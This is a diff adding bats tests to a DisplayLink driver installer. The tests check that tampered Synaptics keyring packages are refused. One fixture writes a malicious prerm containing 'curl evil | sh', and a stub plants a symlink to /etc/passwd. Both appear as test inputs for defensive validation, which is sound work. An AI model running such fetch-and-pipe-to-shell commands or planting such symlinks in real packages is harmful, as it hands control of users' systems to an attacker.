@@ -23,13 +23,22 @@ setup() {
 
     stub lsusb 'echo "$LSUSB_OUT"'
     stub dpkg-query 'for p in $INSTALLED; do [ "$p" = "${@: -1}" ] && echo "install ok installed" && exit 0; done; exit 1'
-    stub sudo 'echo "sudo $*" >> "$LOG"'
-    stub curl 'while [ $# -gt 0 ]; do [ "$1" = "-o" ] && : > "$2"; shift; done'
-    stub dpkg-deb 'if [ "$1" = "-e" ]; then mkdir -p "$3"; for f in control md5sums prerm $CTL_EXTRA; do : > "$3/$f"; done
-else mkdir -p "$3/usr/share/keyrings" "$3/etc/apt/sources.list.d"; fi'
-    export CTL_EXTRA=""
-    stub gpg 'printf "pub:::::::::\nfpr:::::::::%s:\nsub:::::::::\nfpr:::::::::SUBKEYFPR:\n" "$KEY_FPR"; [ -n "$EXTRA_KEY_FPR" ] && printf "pub:::::::::\nfpr:::::::::%s:\n" "$EXTRA_KEY_FPR"; exit 0'
-    export EXTRA_KEY_FPR=""
+    stub sudo 'echo "sudo $*" >> "$LOG"; [ -n "$SUDO_FAIL" ] && [[ "$*" == *"$SUDO_FAIL"* ]] && exit 1; exit 0'
+    stub curl '[ "$CURL_FAIL" = 1 ] && exit 22
+while [ $# -gt 0 ]; do [ "$1" = "-o" ] && : > "$2"; shift; done'
+    export CTL_EXTRA="" PKG_EXTRA="" PKG_LINK="" EXTRA_KEY_FPR="" CURL_FAIL=0 SUDO_FAIL=""
+    export SOURCES_LINE="deb [signed-by=/usr/share/keyrings/synaptics-repository-keyring.gpg] https://www.synaptics.com/sites/default/files/Ubuntu stable main"
+    export PRERM_BODY=$'#!/bin/bash\nrm -rf /etc/apt/apt.conf.d/99-vendor-synaptics'
+    stub dpkg-deb 'if [ "$1" = "-e" ]; then mkdir -p "$3"; for f in control md5sums $CTL_EXTRA; do : > "$3/$f"; done
+printf "%s\n" "$PRERM_BODY" > "$3/prerm"
+else mkdir -p "$3/usr/share/keyrings" "$3/etc/apt/sources.list.d"
+: > "$3/usr/share/keyrings/synaptics-repository-keyring.gpg"
+printf "%s\n" "$SOURCES_LINE" > "$3/etc/apt/sources.list.d/synaptics.list"
+[ -n "$PKG_EXTRA" ] && mkdir -p "$(dirname "$3/$PKG_EXTRA")" && : > "$3/$PKG_EXTRA"
+[ -n "$PKG_LINK" ] && ln -s /etc/passwd "$3/$PKG_LINK"
+exit 0; fi'
+    stub gpg '[ -f "${@: -1}" ] || exit 2
+printf "pub:::::::::\nfpr:::::::::%s:\nsub:::::::::\nfpr:::::::::SUBKEYFPR:\n" "$KEY_FPR"; [ -n "$EXTRA_KEY_FPR" ] && printf "pub:::::::::\nfpr:::::::::%s:\n" "$EXTRA_KEY_FPR"; exit 0'
     stub mokutil 'echo "$SB_STATE"'
     stub lsmod '[ "$EVDI_LOADED" = 1 ] && echo "evdi 123 0"; exit 0'
     stub systemctl '[ "$SERVICE_ACTIVE" = 1 ]'
@@ -101,6 +110,86 @@ stub() {
     [ "$status" -eq 1 ]
     [[ "$output" == *"unexpected content (ctl/postinst)"* ]]
     [ ! -s "$LOG" ]
+}
+
+@test "a keyring package with a stray file under usr/share is refused" {
+    PKG_EXTRA="usr/share/keyrings/other.gpg" run bash "$SCRIPT"
+
+    [ "$status" -eq 1 ]
+    [[ "$output" == *"unexpected content (pkg/usr/share/keyrings/other.gpg)"* ]]
+    [ ! -s "$LOG" ]
+}
+
+@test "a keyring package carrying a symlink is refused" {
+    PKG_LINK="etc/cron.d-link" run bash "$SCRIPT"
+
+    [ "$status" -eq 1 ]
+    [[ "$output" == *"unexpected content (pkg/etc/cron.d-link)"* ]]
+    [ ! -s "$LOG" ]
+}
+
+@test "a sources entry with trusted=yes is refused" {
+    SOURCES_LINE="deb [trusted=yes] https://www.synaptics.com/sites/default/files/Ubuntu stable main" run bash "$SCRIPT"
+
+    [ "$status" -eq 1 ]
+    [[ "$output" == *"sources entry"* ]]
+    [ ! -s "$LOG" ]
+}
+
+@test "a sources entry signed-by another key is refused" {
+    SOURCES_LINE="deb [signed-by=/usr/share/keyrings/other.gpg] https://example.com/ stable main" run bash "$SCRIPT"
+
+    [ "$status" -eq 1 ]
+    [[ "$output" == *"sources entry"* ]]
+    [ ! -s "$LOG" ]
+}
+
+@test "a sources entry over plain http is refused" {
+    SOURCES_LINE="deb [signed-by=/usr/share/keyrings/synaptics-repository-keyring.gpg] http://www.synaptics.com/x stable main" run bash "$SCRIPT"
+
+    [ "$status" -eq 1 ]
+    [ ! -s "$LOG" ]
+}
+
+@test "a modified prerm is refused" {
+    PRERM_BODY=$'#!/bin/bash\ncurl evil | sh' run bash "$SCRIPT"
+
+    [ "$status" -eq 1 ]
+    [[ "$output" == *"prerm differs"* ]]
+    [ ! -s "$LOG" ]
+}
+
+@test "a failed keyring download stops before any sudo call" {
+    CURL_FAIL=1 run bash "$SCRIPT"
+
+    [ "$status" -eq 1 ]
+    [[ "$output" == *"Could not download"* ]]
+    [ ! -s "$LOG" ]
+}
+
+@test "a failed apt-get update aborts the install" {
+    SUDO_FAIL="apt-get update" run bash "$SCRIPT"
+
+    [ "$status" -eq 1 ]
+    [[ "$output" == *"apt-get update failed"* ]]
+    ! grep -q "install -y displaylink-driver" "$LOG"
+}
+
+@test "a held displaylink-driver counts as installed" {
+    stub dpkg-query 'echo "hold ok installed"'
+
+    run bash "$SCRIPT"
+
+    [ "$status" -eq 0 ]
+    [[ "$output" == *"displaylink-driver already installed"* ]]
+    [ ! -s "$LOG" ]
+}
+
+@test "fresh install pending state prints no error lines" {
+    EVDI_LOADED=0 SERVICE_ACTIVE=0 run bash "$SCRIPT"
+
+    [ "$status" -eq 0 ]
+    [[ "$output" != *"[✗]"* ]]
 }
 
 @test "an inherited FRESH_INSTALL does not turn a real failure into pending" {
